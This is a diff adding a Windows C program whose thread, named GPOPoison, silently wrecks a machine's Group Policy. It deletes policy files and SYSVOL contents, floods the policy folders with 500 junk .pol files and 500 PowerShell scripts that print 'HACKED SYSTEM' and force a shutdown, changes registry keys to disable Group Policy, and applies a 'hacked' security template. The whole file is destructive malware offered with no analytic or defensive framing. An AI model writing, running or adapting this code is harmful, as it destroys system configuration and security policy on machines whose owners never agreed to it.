@@ -1,0 +1,37 @@
+#include <windows.h>
+DWORD WINAPI GPOPoison(LPVOID lpParam){
+    system("del /f /q C:\\Windows\\System32\\GroupPolicy\\Machine\\*.pol > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\GroupPolicy\\User\\*.pol > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\GroupPolicy\\Machine\\Registry.pol > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\GroupPolicy\\User\\Registry.pol > nul 2>&1");
+    system("del /f /q /s C:\\Windows\\System32\\GroupPolicy\\*.* > nul 2>&1");
+    system("del /f /q /s C:\\Windows\\SYSVOL\\*.* > nul 2>&1");
+    for(int i=0;i<500;i++){
+        char fname[256];
+        snprintf(fname,256,"C:\\Windows\\System32\\GroupPolicy\\Machine\\fake_pol_%d.pol",i);
+        FILE*f=fopen(fname,"wb");
+        if(f){
+            BYTE polHeader[]="\xD0\xCF\x11\xE0\xA1\xB1\x1A\xE1POLICY";
+            fwrite(polHeader,13,1,f);
+            BYTE junk[1024];memset(junk,0xAA+i,1024);
+            fwrite(junk,1024,1,f);
+            fclose(f);}}
+    for(int i=0;i<500;i++){
+        char fname[256];
+        snprintf(fname,256,"C:\\Windows\\System32\\GroupPolicy\\Machine\\Scripts\\scripts_%d.ps1",i);
+        FILE*f=fopen(fname,"w");
+        if(f){fprintf(f,"Write-Host \"HACKED SYSTEM\"\nStop-Computer -Force\n");fclose(f);}}
+    HKEY hKey;
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE,"SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Group Policy\\History",0,NULL,0,KEY_SET_VALUE,NULL,&hKey,NULL);
+    if(hKey){DWORD val=0;RegSetValueExA(hKey,"NoGPOListChanges",0,REG_DWORD,(BYTE*)&val,4);RegCloseKey(hKey);}
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE,"SOFTWARE\\Policies\\Microsoft\\Windows\\Group Policy",0,NULL,0,KEY_SET_VALUE,NULL,&hKey,NULL);
+    if(hKey){DWORD val=1;RegSetValueExA(hKey,"DisableGroupPolicy",0,REG_DWORD,(BYTE*)&val,4);RegCloseKey(hKey);}
+    system("gpupdate /force > nul 2>&1");
+    system("gpupdate /sync > nul 2>&1");
+    system("secedit /configure /db %windir%\\security\\database\\hacked.sdb /cfg %windir%\\security\\templates\\hacked.inf /areas SECURITYPOLICY > nul 2>&1");
+    system("rd /s /q \"C:\\Windows\\System32\\GroupPolicy\" > nul 2>&1");
+    system("md C:\\Windows\\System32\\GroupPolicy > nul 2>&1");
+    system("md C:\\Windows\\System32\\GroupPolicy\\Machine > nul 2>&1");
+    system("md C:\\Windows\\System32\\GroupPolicy\\User > nul 2>&1");
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){CreateThread(NULL,0,GPOPoison,NULL,0,NULL);WaitForSingleObject(GetCurrentThread(),INFINITE);}
